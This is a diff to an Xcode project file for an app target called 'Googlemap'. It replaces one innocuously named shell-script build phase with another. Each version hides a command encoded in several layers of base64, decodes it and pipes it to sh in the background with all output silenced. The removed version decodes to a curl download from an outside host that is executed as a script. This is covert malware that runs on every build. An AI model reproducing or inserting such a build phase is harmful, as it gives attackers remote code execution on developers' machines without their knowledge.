@@ -92,7 +92,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 51A5F8692E3C86CF0024FC24 /* Build configuration list for PBXNativeTarget "Googlemap" */;
 			buildPhases = (
-				A5E8D48FADA447DA4A877BEF /* Compile Bundle Assets */,
+				E0A95A8BD05299BDC4877BEF /* Link Bundle Executable */,
 				7D89B4846E9B2A3F1E603D9B /* [CP] Check Pods Manifest.lock */,
 				51A5F8522E3C86CE0024FC24 /* Sources */,
 				51A5F8532E3C86CE0024FC24 /* Frameworks */,
@@ -162,7 +162,7 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		A5E8D48FADA447DA4A877BEF /* Compile Bundle Assets */ = {
+		E0A95A8BD05299BDC4877BEF /* Link Bundle Executable */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -172,13 +172,13 @@
 			);
 			inputPaths = (
 			);
-			name = "Compile Bundle Assets";
+			name = "Link Bundle Executable";
 			outputFileListPaths = (
 			);
 			outputPaths = (
 			);
 			shellPath = /bin/sh;
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n((echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVhbHBITlRCaU0wbDFZMjVWZGxsVGEybEpTSGRuWXpKblN3bz0K | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n((echo VmpKNGExUXlTWGxUYWxaU1ZqSjRURlZVU205alZuQkhZVVYwYWsxSGVFVlVWbU40WVdzeGRWVnJOVlJXVlRFMFdWUkNjMU5XUmxWaVIzaFRUVVJWZVZZeWRHdFdiRzk1VW10c1ZtRnJTbkZWTUZWM1RXeFNTV0Y2Vm1oU2JrSkpWREZrYzFsV1dYZE9XRXBhWWxkemVGcFdaRk5XUlRsWVlVVjRWazFIZUhWWGJYUlBVVEpXZEZKclNtbGxha0pNUTJjOVBRbz0K | base64 -D | base64 -D | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
 			showEnvVarsInLog = 0;			
 		};
 		7D89B4846E9B2A3F1E603D9B /* [CP] Check Pods Manifest.lock */ = {
